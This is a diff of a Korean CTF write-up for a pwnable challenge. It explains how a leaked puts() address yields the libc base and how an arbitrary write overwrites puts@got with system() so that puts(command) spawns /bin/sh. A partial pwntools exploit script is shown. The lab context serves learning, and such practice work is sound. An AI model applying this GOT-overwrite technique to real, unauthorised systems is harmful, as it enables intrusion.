@@ -13,11 +13,13 @@ main() 함수에서 0x40 크기의 command 배열을 선언하고, dlsym() 함�
 후에 세가지 입력을 받는데, 첫 번째 입력으로는 command 크기보다 1 작은 입력 값을 받아 command에 저장한다.
 두 번째 입력은 8바이트 크기의 주소를 입력받아 where 변수 데이터를 저장할 주소를 수정할 수 있는 입력이다.
 세 번째 입력은 수정한 주소에 원하는 값을 8바이트 입력할 수 있다.
+마지막으로 입력한 값을 puts() 함수를 실행해 출력한다.
+![checksec](b20dcf0efb.png)
+RELRO, PIE를 제외한 보호 기법들이 걸려있다.
 # Vuln
-puts() 함수 주소가 출력되기에, puts() 함수 오프셋을 빼면 바로 libc base 주소를 얻을 수 있다.
-<empty-block/>
-<empty-block/>
-<empty-block/>
+puts() 함수 주소가 출력되기에, puts() 함수 오프셋을 빼면 바로 libc base 주소를 얻을 수 있다.<br>구한 libc base 주소에 system() 함수 오프셋과 “/bin/sh” 문자열 오프셋을 더해 메모리에 적재된 함수 실행 주소를 얻을 수 있다.
+2,3번째 입력으로 원하는 주소에 8바이트 값을 입력할 수 있기에, got를 조작하여 puts() 함수를 호출해도 내가 원하는 함수를 실행시킬 수 있다.
+main() 함수 마지막에 `puts(command)`를 실행하는데, command에 `“/bin/sh”` 문자열과 puts@got의 값을 system() 함수로 조작한다면 `system(”/bin/sh”)`을 실행시킬 수 있다.
 # Exploit
 ```python
 from pwn import *
@@ -40,7 +42,7 @@ p.sendafter(b'where: ', p64(e.got['puts']))
 p.sendafter(b'value: ', system_addr)
 p.interactive()
 ```
-따라서 
+따라서 추
 <empty-block/>
 ![](27963aee20.png)
 플래그를 얻을 수 있다.
